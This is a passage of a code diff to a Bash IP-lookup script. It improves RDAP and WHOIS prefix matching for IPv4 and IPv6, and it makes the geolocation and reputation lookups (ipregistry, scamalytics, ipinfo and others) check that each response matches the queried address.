-        IFS='|' read -r cymru_asn cymru_pfx cymru_cc cymru_rir cymru_date < <(
-            LC_ALL=C awk -F'\\|' '
-            {
-                gsub(/^[" \t]+|[" \t\r]+$/, "", $0)
-                n = split($0, f, "\\|")
-                if (n < 3) next
-                for (i = 1; i <= n; i++) gsub(/^[ \t]+|[ \t]+$/, "", f[i])
-                split(f[2], pf, "/")
-                plen = (pf[2] ~ /^[0-9]+$/ ? pf[2] + 0 : -1)
-                if (plen > best_plen) {
-                    best_plen = plen
-                    split(f[1], as_arr, " ")
-                    asn = as_arr[1]
-                    pfx = f[2]
-                    cc = toupper(f[3])
-                    rir = tolower(f[4])
-                    if (rir == "ripencc") rir = "RIPE"
-                    else if (rir != "") rir = toupper(rir)
-                    dt = (n >= 5 && f[5] ~ /^[0-9]{4}-[0-9]{2}-[0-9]{2}$/ && f[5] !~ /^1970/ ? f[5] : "")
-                }
-            }
-            BEGIN { best_plen = -2 }
-            END { if (best_plen >= -1) printf "%s|%s|%s|%s|%s\n", asn, pfx, cc, rir, dt }' <"$sub_dir/cymru_orig_raw"
-        )
-    fi
-    [[ -z "$cur_asn" && "$cymru_asn" =~ ^[0-9]+$ ]] && cur_asn="$cymru_asn"
-    [[ -z "$bgp_pfx" && -n "$cymru_pfx" ]] && bgp_pfx="$cymru_pfx"
     [[ -z "$rir_cc" && "$cymru_cc" =~ ^[A-Z]{2}$ ]] && rir_cc="$cymru_cc"
 
     local final_rir="${rir_name:-${alloc_rir:-$cymru_rir}}"
@@ -8684,6 +12213,7 @@ probe_authoritative_rir() {
             def is_mnt(s): (s | test("(-MNT$|-NMC$|^MNT-|^MAINT-|^IRT-|^RIPE-NCC|^APNIC-HM|^ARIN-)"; "i"));
             def strip_role(s):
                 clean(s)
+                | sub("[[:space:]]+\\([A-Za-z0-9]+-[A-Za-z0-9-]+\\)$"; "")
                 | sub("([[:space:]]*-[[:space:]]*|[[:space:]]+)(?i:RIPE NCC Role Handle|RIPE Admin|APNIC Admin|ARIN Admin|Role Handle|NOC Contact|Network Team|Technical Contact|Admin Contact|Abuse Contact|Administrator|Admin|NOC|Abuse|Role|Contact|Manager)$"; "")
                 | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";"");
             def all_ents: [ .. | objects | select(has("roles") and (.roles | type == "array")) ];
@@ -8714,6 +12244,7 @@ probe_authoritative_rir() {
             def is_mnt(s): (s | test("(-MNT$|-NMC$|^MNT-|^MAINT-|^IRT-|^RIPE-NCC|^APNIC-HM|^ARIN-)"; "i"));
             def strip_role(s):
                 clean(s)
+                | sub("[[:space:]]+\\([A-Za-z0-9]+-[A-Za-z0-9-]+\\)$"; "")
                 | sub("([[:space:]]*-[[:space:]]*|[[:space:]]+)(?i:RIPE NCC Role Handle|RIPE Admin|APNIC Admin|ARIN Admin|Role Handle|NOC Contact|Network Team|Technical Contact|Admin Contact|Abuse Contact|Administrator|Admin|NOC|Abuse|Role|Contact|Manager)$"; "")
                 | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";"");
             def ip4_int(s):
@@ -8721,17 +12252,91 @@ probe_authoritative_rir() {
                 if ($o | length) == 4 and ($o | all(. >= 0 and . <= 255)) then
                     ((($o[0] * 256 + $o[1]) * 256 + $o[2]) * 256 + $o[3])
                 else -1 end;
-            def match_cidr(cidrs; target):
-                (ip4_int(target)) as $tv |
-                if $tv >= 0 then
-                    ([ cidrs[]? | select(.v4prefix != null and .length != null) |
-                       (ip4_int(.v4prefix)) as $sv |
-                       (pow(2; 32 - (.length | tonumber))) as $sz |
-                       select($sv >= 0 and $tv >= $sv and $tv < ($sv + $sz)) |
-                       "\(.v4prefix)/\(.length)"
-                     ][0] // ([cidrs[]? | select(.v4prefix != null) | "\(.v4prefix)/\(.length)"][0] // ""))
+            def hex_nibble(c):
+                ("0123456789abcdef" | index(c));
+            def hex4_bits(g):
+                (("0000" + (g | ascii_downcase))[-4:]) as $h |
+                [ range(0; 4) as $i | (hex_nibble($h[$i:($i+1)]) // 0) as $v |
+                  ((($v / 8) | floor) % 2), ((($v / 4) | floor) % 2), ((($v / 2) | floor) % 2), ($v % 2)
+                ] | map(tostring) | join("");
+            def ip6_bits(s):
+                (s | sub("%.*$"; "")) as $c |
+                if ($c | contains(":")) | not then ""
                 else
-                    ([ cidrs[]? | select(.v6prefix != null and .length != null) | "\(.v6prefix)/\(.length)" ][0] // "")
+                    (if ($c | contains("::")) then
+                        ($c | split("::")) as $p |
+                        (if ($p[0] // "") == "" then [] else ($p[0] | split(":")) end) as $l |
+                        (if ($p[1] // "") == "" then [] else ($p[1] | split(":")) end) as $r |
+                        (8 - ($l | length) - ($r | length)) as $z |
+                        if $z < 1 then [] else ($l + ([range(0; $z) | "0"]) + $r) end
+                     else ($c | split(":")) end) as $gs |
+                    if ($gs | length) == 8 then ($gs | map(hex4_bits(.)) | join("")) else "" end
+                end;
+            def range_to_v4_cidr($sa; $ea; $tv):
+                (ip4_int($sa // "")) as $s1 |
+                (ip4_int($ea // "")) as $s2 |
+                if ($s1 >= 0 and $s2 >= $s1) then
+                    if ($tv >= $s1 and $tv <= $s2) then
+                        ($s2 - $s1 + 1) as $cnt |
+                        ((($cnt | log) / (2 | log)) | round) as $lg |
+                        if ($lg >= 0 and $lg <= 32 and (pow(2; $lg) == $cnt) and (($s1 % $cnt) == 0)) then
+                            "\(($sa // "") | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";""))/\(32 - $lg)"
+                        else
+                            "\(($sa // "") | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";"")) - \(($ea // "") | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";""))"
+                        end
+                    else "__MISMATCH__" end
+                else "" end;
+            def range_to_v6_cidr($sa; $ea; $tb):
+                (ip6_bits($sa // "")) as $sb1 |
+                (ip6_bits($ea // "")) as $sb2 |
+                if ($sb1 != "" and $sb2 != "") then
+                    if ($tb != "" and $tb >= $sb1 and $tb <= $sb2) then
+                        ([ range(0; 129) as $pl |
+                           select(($sb1[0:$pl] == $sb2[0:$pl]) and
+                                  ($pl == 128 or (($sb1[$pl:] | test("^0+$")) and ($sb2[$pl:] | test("^1+$"))))) |
+                           $pl
+                         ][0] // -1) as $pl6 |
+                        if (($pl6 | type) == "number" and $pl6 >= 0) then
+                            "\(($sa // "") | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";""))/\($pl6)"
+                        else
+                            "\(($sa // "") | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";"")) - \(($ea // "") | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";""))"
+                        end
+                    else "__MISMATCH__" end
+                else "" end;
+            def match_cidr($cidrs; $target; $sa; $ea):
+                ([ $cidrs[]? | select((.v4prefix != null or .v6prefix != null) and .length != null) ]) as $any_c |
+                (ip4_int($target)) as $tv |
+                if $tv >= 0 then
+                    ([ $cidrs[]? | select(.v4prefix != null and .length != null) ]) as $v4c |
+                    ([ $v4c[] |
+                       (.length | tonumber? // -1) as $pl |
+                       (ip4_int(.v4prefix)) as $sv |
+                       select($pl >= 0 and $pl <= 32 and $sv >= 0) |
+                       (pow(2; 32 - $pl)) as $sz |
+                       select($tv >= $sv and $tv < ($sv + $sz)) |
+                       { p: "\(.v4prefix)/\($pl)", l: $pl }
+                     ] | sort_by(-.l)[0].p // null) as $hit4 |
+                    if $hit4 != null then $hit4
+                    elif ((($sa // "") | contains(":")) or (($ea // "") | contains(":"))) then "__MISMATCH__"
+                    elif ($any_c | length) > 0 then
+                        (range_to_v4_cidr($sa; $ea; $tv)) as $r4 |
+                        if ($r4 != "" and $r4 != "__MISMATCH__") then $r4 else "__MISMATCH__" end
+                    else range_to_v4_cidr($sa; $ea; $tv) end
+                else
+                    (ip6_bits($target)) as $tb |
+                    ([ $cidrs[]? | select(.v6prefix != null and .length != null) ]) as $v6c |
+                    ([ $v6c[] |
+                       (.length | tonumber? // -1) as $pl |
+                       (ip6_bits(.v6prefix)) as $sb |
+                       select($tb != "" and $sb != "" and $pl >= 0 and $pl <= 128 and ($tb[0:$pl] == $sb[0:$pl])) |
+                       { p: "\(.v6prefix)/\($pl)", l: $pl }
+                     ] | sort_by(-.l)[0].p // null) as $hit6 |
+                    if $hit6 != null then $hit6
+                    elif ((ip4_int($sa // "") >= 0) or (ip4_int($ea // "") >= 0)) then "__MISMATCH__"
+                    elif ($any_c | length) > 0 then
+                        (range_to_v6_cidr($sa; $ea; $tb)) as $r6 |
+                        if ($r6 != "" and $r6 != "__MISMATCH__") then $r6 else "__MISMATCH__" end
+                    else range_to_v6_cidr($sa; $ea; $tb) end
                 end;
             def all_ents: [ .. | objects | select(has("roles") and (.roles | type == "array")) ];
             ((.port43 // "") | ascii_downcase) as $p43 |
@@ -8757,29 +12362,32 @@ probe_authoritative_rir() {
             ([ $ents[] | (.handle // "") | ascii_upcase | select(. != "" and (. | startswith("RIPE-NCC") | not)) ] | unique | join(",")) as $mnts |
             ([ .events[]? | select(.eventAction == "registration") | .eventDate[0:10] | select(startswith("1970") | not) ][0] // "") as $reg_d |
             ([ .events[]? | select(.eventAction == "last changed") | .eventDate[0:10] | select(startswith("1970") | not) ][0] // "") as $chg_d |
-            "rdap_rir=" + $rrir,
-            "rdap_pfx=" + match_cidr(.cidr0_cidrs // []; $qip),
-            "rdap_name=" + clean(.name),
-            "rdap_type=" + clean(.type),
-            "rdap_cc=" + (clean(.country) | ascii_upcase | if length == 2 then . else "" end),
-            "rdap_org_strict=" + $t1,
-            "rdap_org_admin=" + $t2,
-            "rdap_ip_mnts=" + $mnts,
-            "rdap_reg_date=" + $reg_d,
-            "rdap_chg_date=" + $chg_d
+            (match_cidr(.cidr0_cidrs // []; $qip; .startAddress; .endAddress)) as $rpfx |
+            if $rpfx == "__MISMATCH__" then empty else
+                "rdap_rir=" + $rrir,
+                "rdap_pfx=" + $rpfx,
+                "rdap_name=" + clean(.name),
+                "rdap_type=" + clean(.type),
+                "rdap_cc=" + (clean(.country) | ascii_upcase | if length == 2 then . else "" end),
+                "rdap_org_strict=" + $t1,
+                "rdap_org_admin=" + $t2,
+                "rdap_ip_mnts=" + $mnts,
+                "rdap_reg_date=" + $reg_d,
+                "rdap_chg_date=" + $chg_d
+            end
         ' <"$sub_dir/rdap_ip_raw" >"$sub_dir/rdap_ip" 2>/dev/null || true
     fi
 
     # 4. Parse authoritative RIR WHOIS & active-origin IRR route objects + Leasing Marketplaces
     if [[ -s "$sub_dir/whois_raw" ]]; then
-        jq -r --arg ca "$cur_asn" '
+        jq -r --arg ca "$cur_asn" --arg qip "$ip" '
             def clean(x):
                 if x == null then ""
                 else (x|tostring|gsub("&amp;"; "&")|gsub("[\r\n]"; " ")|sub("^[[:space:]]+";"")|sub("[[:space:]]+$";""))
                 end;
             def detect_lease(m):
                 (m | ascii_downcase) as $ml |
-                if ($ml | test("netutils-mnt|ipxo|maint-as834")) then "IPXO"
+                if ($ml | test("netutils-mnt|ipxo|maint-as834([^0-9]|$)")) then "IPXO"
                 elif ($ml | test("larus-mnt|mnt-larus|maint-larus")) then "LARUS"
                 elif ($ml | test("interlir")) then "InterLIR"
                 elif ($ml | test("heficed|kronos-mnt")) then "Heficed"
@@ -8787,10 +12395,78 @@ probe_authoritative_rir() {
                 elif ($ml | test("hilco-mnt|ipv4global")) then "IPv4.Global"
                 elif ($ml | test("daintycloud|alphainfo")) then "AlphaInfo"
                 else "" end;
+            def ip4_int(s):
+                (s | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";"") | split(".") | map(tonumber? // -1)) as $o |
+                if ($o | length) == 4 and ($o | all(. >= 0 and . <= 255)) then
+                    ((($o[0] * 256 + $o[1]) * 256 + $o[2]) * 256 + $o[3])
+                else -1 end;
+            def hex_nibble(c): ("0123456789abcdef" | index(c));
+            def hex4_bits(g):
+                (("0000" + (g | ascii_downcase))[-4:]) as $h |
+                [ range(0; 4) as $i | (hex_nibble($h[$i:($i+1)]) // 0) as $v |
+                  ((($v / 8) | floor) % 2), ((($v / 4) | floor) % 2), ((($v / 2) | floor) % 2), ($v % 2)
+                ] | map(tostring) | join("");
+            def ip6_bits(s):
+                (s | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";"") | sub("%.*$"; "")) as $c |
+                if ($c | contains(":")) | not then ""
+                else
+                    (if ($c | contains("::")) then
+                        ($c | split("::")) as $p |
+                        (if ($p[0] // "") == "" then [] else ($p[0] | split(":")) end) as $l |
+                        (if ($p[1] // "") == "" then [] else ($p[1] | split(":")) end) as $r |
+                        (8 - ($l | length) - ($r | length)) as $z |
+                        if $z < 1 then [] else ($l + ([range(0; $z) | "0"]) + $r) end
+                     else ($c | split(":")) end) as $gs |
+                    if ($gs | length) == 8 then ($gs | map(hex4_bits(.)) | join("")) else "" end
+                end;
+            def match_one_spec(spec; tv; tb):
+                (clean(spec)) as $sp |
+                if ($sp | contains("/")) then
+                    ($sp | split("/")) as $ab |
+                    ($ab[1] | tonumber? // -1) as $pl |
+                    if tv >= 0 and $pl >= 0 and $pl <= 32 then
+                        (ip4_int($ab[0])) as $sv |
+                        (pow(2; 32 - $pl)) as $sz |
+                        if ($sv >= 0 and tv >= $sv and tv < ($sv + $sz)) then { p: "\($ab[0] | sub("^[[:space:]]+";""))/\($pl)", s: (1000 + $pl) } else null end
+                    elif tb != "" and $pl >= 0 and $pl <= 128 then
+                        (ip6_bits($ab[0])) as $sb |
+                        if ($sb != "" and tb[0:$pl] == $sb[0:$pl]) then { p: "\($ab[0] | sub("^[[:space:]]+";""))/\($pl)", s: (1000 + $pl) } else null end
+                    else null end
+                elif (tv >= 0 and ($sp | contains("-"))) then
+                    ($sp | split("-")) as $ab |
+                    (ip4_int($ab[0])) as $s1 | (ip4_int($ab[1])) as $s2 |
+                    if ($s1 >= 0 and $s2 >= $s1 and tv >= $s1 and tv <= $s2) then
+                        ($s2 - $s1 + 1) as $cnt |
+                        ((($cnt | log) / (2 | log)) | round) as $lg |
+                        (if ($lg >= 0 and $lg <= 32 and (pow(2; $lg) == $cnt) and (($s1 % $cnt) == 0)) then
+                            "\($ab[0] | sub("^[[:space:]]+";"") | sub("[[:space:]]+$";""))/\(32 - $lg)"
+                         else $sp end) as $norm_p |
+                        { p: $norm_p, s: (1000 + (32 - ((($cnt | log) / (2 | log))))) }
+                    else null end
+                else null end;
+            def rec_match(rec; tv; tb):
+                ([ rec[]? | select((.key|ascii_downcase) as $k | $k=="cidr" or $k=="inetnum" or $k=="inet6num" or $k=="netrange") |
+                   (.value | tostring | split(","))[] | match_one_spec(.; tv; tb) | select(. != null)
+                 ] | sort_by(-.s)[0] // null);
+            (ip4_int($qip)) as $tv |
+            (ip6_bits($qip)) as $tb |
             (.data.records // []) as $all_recs |
             ([ $all_recs[] | select(any(.[]; (.key|ascii_downcase) as $k | $k=="inetnum" or $k=="inet6num" or $k=="netrange" or $k=="cidr")) ]) as $net_recs |
-            (if ($net_recs|length) > 0 then $net_recs[-1] elif ($all_recs|length) > 0 then $all_recs[-1] else [] end) as $last |
-            ([ $last[]? | select((.key|ascii_downcase) as $k | $k=="cidr" or $k=="inetnum" or $k=="inet6num") | .value | select(contains("/")) ][0] // "") as $wpfx |
+            ([ range(0; $net_recs | length) as $idx |
+               $net_recs[$idx] as $r |
+               (rec_match($r; $tv; $tb)) as $m |
+               { r: $r, idx: $idx, s: (if $m != null then $m.s else -1 end), mp: (if $m != null then $m.p else "" end) }
+             ]) as $scored |
+            (if ($scored | map(select(.s >= 0)) | length) > 0 then
+                ($scored | map(select(.s >= 0)) | sort_by(.s, .idx)[-1])
+             elif ($net_recs | length) == 0 and ($all_recs | length) > 0 then
+                { r: $all_recs[-1], idx: 0, s: -1, mp: "" }
+             else
+                { r: [], idx: 0, s: -1, mp: "" }
+             end) as $win |
+            ($win.r) as $last |
+            (if ($win.mp != "") then $win.mp
+             else ([ $last[]? | select((.key|ascii_downcase) as $k | $k=="cidr" or $k=="inetnum" or $k=="inet6num") | .value | select(contains("/")) ][0] // "") end) as $wpfx |
             ([ $last[]? | select((.key|ascii_downcase)=="netname") | .value ][0]) as $wnet |
             ([ $last[]? | select((.key|ascii_downcase) as $k | $k=="org-name" or $k=="organization" or $k=="custname" or $k=="owner") | clean(.value) | sub("[[:space:]]+\\([A-Z0-9-]+\\)$"; "") ][0]) as $worg_strict |
             ([ $last[]? | select((.key|ascii_downcase)=="descr") | .value ][0]) as $wdescr |
@@ -8808,7 +12484,13 @@ probe_authoritative_rir() {
                  ([.[]? | select((.key|ascii_downcase) as $k | $k=="route" or $k=="route6") | clean(.value)][0] // "") as $rp |
                  .[]? | select((.key|ascii_downcase) as $k | $k=="mnt-by" or $k=="remarks") | {p: $rp, m: clean(.value)})
              ] | map(. + {l: detect_lease(.m)}) | map(select(.l != "")) | .[0] // null) as $lease |
-            ([ $last[]? | select((.key|ascii_downcase) as $k | $k=="geofeed" or $k=="remarks") | clean(.value) | capture("(?<u0>https://[A-Za-z0-9._~:/?#\\[\\]@!$&()*+,;=%-]+\\.(?:csv|txt))"; "i") | .u0 ][0] // "") as $wgf |
+            ([ $last[]? |
+               (if ((.key|ascii_downcase) == "geofeed") then
+                   (clean(.value) | capture("(?<u0>https://[A-Za-z0-9._~:/?#\\[\\]@!$&()*+,;=%-]+)"; "i") | .u0)
+                elif ((.key|ascii_downcase) == "remarks") then
+                   (clean(.value) | (capture("(?i:geofeed)[[:space:]:]+(?<u0>https://[A-Za-z0-9._~:/?#\\[\\]@!$&()*+,;=%-]+)") // capture("(?<u0>https://[A-Za-z0-9._~:/?#\\[\\]@!$&()*+,;=%-]+\\.(?:csv|txt))"; "i")) | .u0)
+                else empty end)
+             ][0] // "") as $wgf |
             "w_pfx=" + clean($wpfx),
             "w_netname=" + clean($wnet),
             "w_org_strict=" + clean($worg_strict),
@@ -8939,6 +12621,7 @@ probe_authoritative_rir() {
 
     {
         echo "auth_asn=$cur_asn"
+        echo "asn_unassigned=$asn_confirmed_unassigned"
         echo "bgp_pfx=$bgp_pfx"
         echo "rir=$final_rir"
         echo "rir_pfx=$final_rir_pfx"
@@ -8956,12 +12639,21 @@ probe_authoritative_rir() {
 
 probe_db_iplark_ptr() {
     local ip="$1" out="$2"
-    local resp ptr
+    local resp r_ip ptr
     resp=$(curl_aux -fsS --max-time 5 "https://iplark.com/ipapi/public/ptr?ip=${ip}")
-    if [[ -n "$resp" ]] && jq -e . >/dev/null 2>&1 <<<"$resp"; then
+    if [[ -n "$resp" ]] && jq -e 'type == "object"' >/dev/null 2>&1 <<<"$resp"; then
+        r_ip=$(jq -r '.ip // .query // .addr // empty' <<<"$resp")
+        if [[ -n "$r_ip" ]] && ! same_canonical_ip "$r_ip" "$ip"; then
+            return 0
+        fi
         ptr=$(jq -r '.rdns // empty' <<<"$resp")
-        [[ -n "$ptr" && "$ptr" != "null" && "$ptr" != "$ip" ]] && echo "ptr=$ptr" >"$out"
+        if [[ -n "$ptr" && "$ptr" != "null" ]] && ! same_canonical_ip "$ptr" "$ip"; then
+            printf 'ptr=%s\nptr_checked=1\n' "$ptr" >"$out"
+        elif jq -e 'has("rdns")' >/dev/null 2>&1 <<<"$resp"; then
+            printf 'ptr_checked=1\n' >"$out"
+        fi
     fi
+    return 0
 }
 
 probe_db_ipregistry() {
@@ -8984,9 +12676,21 @@ probe_db_ipregistry() {
     if [[ -z "$resp" ]] || ! jq -e '.ip' >/dev/null 2>&1 <<<"$resp"; then
         return 0
     fi
+    local r_ip
+    r_ip=$(jq -r '.ip // empty' <<<"$resp")
+    same_canonical_ip "$r_ip" "$ip" || return 0
     jq -r '
         def b(x): if x == null then "" else (x|tostring) end;
         def s(x): if x == null then "" else (x|tostring|gsub("[\r\n|]"; " ")) end;
+        def b1(v): if (v | type) == "boolean" then (v | tostring) else "" end;
+        def bor(a; c):
+            if (a == true or c == true) then "true"
+            elif (a == false and c == false) then "false"
+            else "" end;
+        def bor3(a; c; d):
+            if (a == true or c == true or d == true) then "true"
+            elif (a == false and c == false and d == false) then "false"
+            else "" end;
         "utype=" + (.connection.type // ""),
         "ctype=" + (.company.type // ""),
         "cc=" + (.location.country.code // ""),
@@ -8997,11 +12701,12 @@ probe_db_ipregistry() {
         "lon=" + b(.location.longitude),
         "tz=" + s(.time_zone.id),
         "ptr=" + (.hostname // ""),
-        "proxy=" + b(.security.is_proxy or .security.is_residential_proxy),
-        "tor=" + b(.security.is_tor or .security.is_tor_exit),
-        "vpn=" + b(.security.is_vpn),
-        "srv=" + b(.security.is_cloud_provider),
-        "abuse=" + b(.security.is_abuser or .security.is_attacker or .security.is_threat)
+        "ptr_checked=" + (if has("hostname") then "1" else "" end),
+        "proxy=" + bor(.security.is_proxy; .security.is_residential_proxy),
+        "tor=" + bor(.security.is_tor; .security.is_tor_exit),
+        "vpn=" + b1(.security.is_vpn),
+        "srv=" + b1(.security.is_cloud_provider),
+        "abuse=" + bor3(.security.is_abuser; .security.is_attacker; .security.is_threat)
     ' <<<"$resp" >"$out"
 }
 
@@ -9013,16 +12718,44 @@ probe_db_scamalytics() {
         html=$(curl_s "$stack" "https://scamalytics.com/ip/${ip}" -fsSL --max-time 8 -A "$UA_CHROME" 2>/dev/null || true)
     fi
     if [[ -n "$html" && "$html" == *"Fraud Score"* ]]; then
-        local score cc vpn tor srv pub_px web_px bot ext_bl proxy="false"
-        score=$(printf '%s' "$html" | grep -oE '"score"[[:space:]]*:[[:space:]]*"[0-9]+"' | head -n 1 | grep -oE '[0-9]+')
-        [[ -z "$score" ]] && score=$(printf '%s' "$html" | grep -oE 'Fraud Score:[[:space:]]*[0-9]+' | head -n 1 | grep -oE '[0-9]+')
-        cc=$(printf '%s' "$html" | awk '/<th>Country Code<\/th>/{getline; gsub(/<[^>]+>|[[:space:]]/, ""); print; exit}')
+        local score cc vpn tor srv pub_px web_px bot ext_bl proxy="" flat_html scam_ip=""
+        flat_html=$(printf '%s' "$html" | tr '\r\n' '  ')
+        scam_ip=$(printf '%s' "$flat_html" | sed -nE 's/.*"ip"[[:space:]]*:[[:space:]]*"([^"]+)".*/\1/p' | head -n 1)
+        if [[ -z "$scam_ip" ]]; then
+            local h1_txt h1_v4 h1_tok h1_cand
+            h1_txt=$(printf '%s' "$flat_html" | sed -nE 's/.*<[hH]1[^>]*>(.*)<\/[hH]1>.*/\1/p' | sed -E 's/<[^>]+>/ /g' | head -n 1)
+            h1_v4=$(printf '%s' "$h1_txt" | grep -oE '[0-9]{1,3}(\.[0-9]{1,3}){3}' | head -n 1 || true)
+            if [[ -n "$h1_v4" && -n "$(canon_ip "$h1_v4")" ]]; then
+                scam_ip="$h1_v4"
+            else
+                for h1_tok in $h1_txt; do
+                    h1_cand=$(printf '%s' "$h1_tok" | sed -E 's/^[^A-Za-z0-9:]+//; s/^[Ii][Pp]([Vv][46])?://; s/^[^0-9A-Fa-f:]+//; s/[^0-9A-Fa-f:]+$//; s/([^:]):$/\1/')
+                    if [[ -n "$(canon_ip "$h1_cand")" ]]; then
+                        scam_ip="$h1_cand"
+                        break
+                    fi
+                done
+            fi
+        fi
+        if [[ -n "$scam_ip" ]] && ! same_canonical_ip "$scam_ip" "$ip"; then
+            return 0
+        fi
+        score=$(printf '%s' "$flat_html" | sed -nE 's/.*"score"[[:space:]]*:[[:space:]]*"?([0-9]+(\.[0-9]+)?)"?([[:space:],}]|$).*/\1/p' | head -n 1)
+        if [[ -z "$score" ]]; then
+            score=$(printf '%s' "$flat_html" | sed -nE 's/.*Fraud Score:[[:space:]]*([0-9]+(\.[0-9]+)?)([^0-9A-Za-z._-]|$).*/\1/p' | head -n 1)
+        fi
+        score=$(norm_risk_score "$score")
+        cc=$(printf '%s' "$flat_html" | sed -nE 's/.*<th>[[:space:]]*Country Code[[:space:]]*<\/th>[[:space:]]*<td[^>]*>[[:space:]]*([A-Za-z]{2})[[:space:]]*<\/td>.*/\1/p' | head -n 1 | tr '[:lower:]' '[:upper:]')
 
         extract_scam_row() {
-            local label="$1"
-            local val
-            val=$(printf '%s' "$html" | awk -v lbl="$label" '$0 ~ "<th>"lbl"</th>" {getline; if ($0 ~ />Yes</) print "true"; else if ($0 ~ />No</) print "false"; exit}')
-            printf '%s' "$val"
+            local label="$1" raw_td clean_td
+            raw_td=$(printf '%s' "$flat_html" | sed -nE "s/.*<th>[[:space:]]*${label}[[:space:]]*<\\/th>[[:space:]]*<td[^>]*>([^<]*)<\\/td>.*/\\1/p" | head -n 1)
+            clean_td=$(printf '%s' "${raw_td,,}" | sed -E 's/&nbsp;/ /g; s/^[[:space:]]+//; s/[[:space:]]+$//')
+            case "$clean_td" in
+                yes|true) printf 'true' ;;
+                no|false) printf 'false' ;;
+                *)        printf '' ;;
+            esac
         }
         vpn=$(extract_scam_row "Anonymizing VPN")
         tor=$(extract_scam_row "Tor Exit Node")
@@ -9038,7 +12771,7 @@ probe_db_scamalytics() {
             proxy=""
         fi
         ext_bl=""
-        if [[ "$html" =~ \"is_blacklisted_external\"[[:space:]]*:[[:space:]]*(true|false) ]]; then
+        if [[ "$flat_html" =~ \"is_blacklisted_external\"[[:space:]]*:[[:space:]]*(true|false) ]]; then
             ext_bl="${BASH_REMATCH[1]}"
         fi
         cat <<EOF >"$out"
@@ -9060,20 +12793,27 @@ probe_db_ipinfo() {
     local resp
     resp=$(curl_s "$stack" "https://ipinfo.io/widget/demo/${ip}" -fsS --max-time 6 \
         -A "$UA_CHROME" -H "Referer: https://ipinfo.io/" 2>/dev/null || true)
-    if [[ -z "$resp" ]] || ! jq -e '.data.ip' >/dev/null 2>&1 <<<"$resp"; then
+    if [[ -z "$resp" ]] || ! jq -e '.data.ip or .country' >/dev/null 2>&1 <<<"$resp"; then
         resp=$(curl_aux -fsS --max-time 6 -A "$UA_CHROME" -H "Referer: https://ipinfo.io/" \
             "https://ipinfo.io/widget/demo/${ip}")
     fi
-    if [[ -z "$resp" ]] || ! jq -e '.data.ip' >/dev/null 2>&1 <<<"$resp"; then
+    if [[ -z "$resp" ]] || ! jq -e '.data.ip or .country' >/dev/null 2>&1 <<<"$resp"; then
+        return 0
+    fi
+    local r_ip
+    r_ip=$(jq -r '.data.ip // .ip // empty' <<<"$resp")
+    if [[ -n "$r_ip" ]] && ! same_canonical_ip "$r_ip" "$ip"; then
         return 0
     fi
     jq -r '
         def b(x): if x == null then "" else (x|tostring) end;
+        def b1(x): if (x | type) == "boolean" then (x|tostring) else "" end;
         def s(x): if x == null then "" else (x|tostring|gsub("[\r\n|]"; " ")) end;
-        .data as $d |
+        (if (.data | type) == "object" then .data else . end) as $d |
+        (($d.privacy | type) == "object") as $has_priv |
         (($d.loc // "") | split(",")) as $ll |
-        ($d.asn.type // "") as $at |
-        ($d.company.type // $at) as $ct |
+        (if ($d.asn | type) == "object" then ($d.asn.type // "") else "" end) as $at |
+        (if ($d.company | type) == "object" then ($d.company.type // "") else "" end) as $ct |
         "cc=" + ($d.country // ""),
         "region=" + s($d.region),
         "city=" + s($d.city),
@@ -9083,16 +12823,21 @@ probe_db_ipinfo() {
         "tz=" + s($d.timezone),
         "ctype=" + $ct,
         "utype=" + (
-            if $d.privacy.tor == true then "tor"
-            elif $d.privacy.vpn == true then "vpn"
-            elif ($d.privacy.proxy == true or $d.privacy.relay == true) then "proxy"
-            elif $d.privacy.hosting == true then "hosting"
+            if ($has_priv and $d.privacy.tor == true) then "tor"
+            elif ($has_priv and $d.privacy.vpn == true) then "vpn"
+            elif ($has_priv and ($d.privacy.proxy == true or $d.privacy.relay == true)) then "proxy"
+            elif ($has_priv and $d.privacy.hosting == true) then "hosting"
             else $at end
         ),
-        "proxy=" + b(($d.privacy.proxy == true) or ($d.privacy.relay == true)),
-        "tor=" + b($d.privacy.tor),
-        "vpn=" + b($d.privacy.vpn),
-        "srv=" + b($d.privacy.hosting)
+        "proxy=" + (
+            if ($has_priv | not) then ""
+            elif ($d.privacy.proxy == true or $d.privacy.relay == true) then "true"
+            elif ($d.privacy.proxy == false and $d.privacy.relay == false) then "false"
+            else "" end
+        ),
+        "tor=" + (if $has_priv then b1($d.privacy.tor) else "" end),
+        "vpn=" + (if $has_priv then b1($d.privacy.vpn) else "" end),
+        "srv=" + (if $has_priv then b1($d.privacy.hosting) else "" end)
     ' <<<"$resp" >"$out"
 }
 
@@ -9107,6 +12852,11 @@ probe_db_ipwhois() {
     decoded=$(jq -r '.html // empty' <<<"$raw" 2>/dev/null | base64 -d 2>/dev/null | \
         sed -E 's/<\/?span[^>]*>//g; s/<[^>]+>[^<]*<\/[^>]+>//g; s/^([[:space:]]*)([a-z_]+)[[:space:]]*\{/\1"\2": {/g' || true)
     if [[ -z "$decoded" ]] || ! jq -e '.success' >/dev/null 2>&1 <<<"$decoded"; then
+        return 0
+    fi
+    local r_ip
+    r_ip=$(jq -r '.ip // empty' <<<"$decoded")
+    if [[ -n "$r_ip" ]] && ! same_canonical_ip "$r_ip" "$ip"; then
         return 0
     fi
     jq -r '
@@ -9133,6 +12883,9 @@ probe_db_ipquery() {
     if [[ -z "$resp" ]] || ! jq -e '.ip' >/dev/null 2>&1 <<<"$resp"; then
         return 0
     fi
+    local r_ip
+    r_ip=$(jq -r '.ip // empty' <<<"$resp")
+    same_canonical_ip "$r_ip" "$ip" || return 0
     jq -r '
         def b(x): if x == null then "" else (x|tostring) end;
         def s(x): if x == null then "" else (x|tostring|gsub("[\r\n|]"; " ")) end;
@@ -9143,14 +12896,65 @@ probe_db_ipquery() {
         "lat=" + b(.location.latitude),
         "lon=" + b(.location.longitude),
         "tz=" + s(.location.timezone),
-        "score=" + b(.risk.risk_score),
         "proxy=" + b(.risk.is_proxy),
         "tor=" + b(.risk.is_tor),
         "vpn=" + b(.risk.is_vpn),
         "srv=" + b(.risk.is_datacenter),
         "mobile=" + b(.risk.is_mobile),
